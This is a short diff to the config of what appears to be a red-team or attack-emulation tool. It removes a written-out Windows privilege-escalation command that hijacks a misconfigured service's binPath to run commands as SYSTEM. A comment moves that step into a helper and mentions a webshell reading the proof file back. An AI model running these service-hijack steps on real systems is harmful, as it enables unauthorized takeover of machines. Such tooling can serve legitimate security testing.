@@ -86,14 +86,10 @@ export default {
   privesc: {
     stage: "Privilege Escalation (T1543.003)",
     detail: "svc_tomcat -> SYSTEM by hijacking the misconfigured SiriusBackup service",
-    steps: [
-      { label: "inspect backup service", cmd: "sc qc SiriusBackup" },
-      {
-        label: "escalate + prove (whoami as SYSTEM)",
-        cmd:
-          'sc config SiriusBackup binPath= "cmd /c whoami > C:\\Windows\\Temp\\sirius_priv.txt" & ' +
-          "sc start SiriusBackup & ping -n 3 127.0.0.1 >nul & type C:\\Windows\\Temp\\sirius_priv.txt",
-      },
-    ],
+    // The inspect step is declarative; the actual escalate + SYSTEM proof is
+    // driven by tools.js escalateWindowsSystem() (it needs a staged .bat, a
+    // wait-for-STOPPED, and an Everyone-read grant so the low-priv webshell can
+    // read the SYSTEM-written proof back — none of which fits a command string).
+    steps: [{ label: "inspect backup service", cmd: "sc qc SiriusBackup" }],
   },
 };
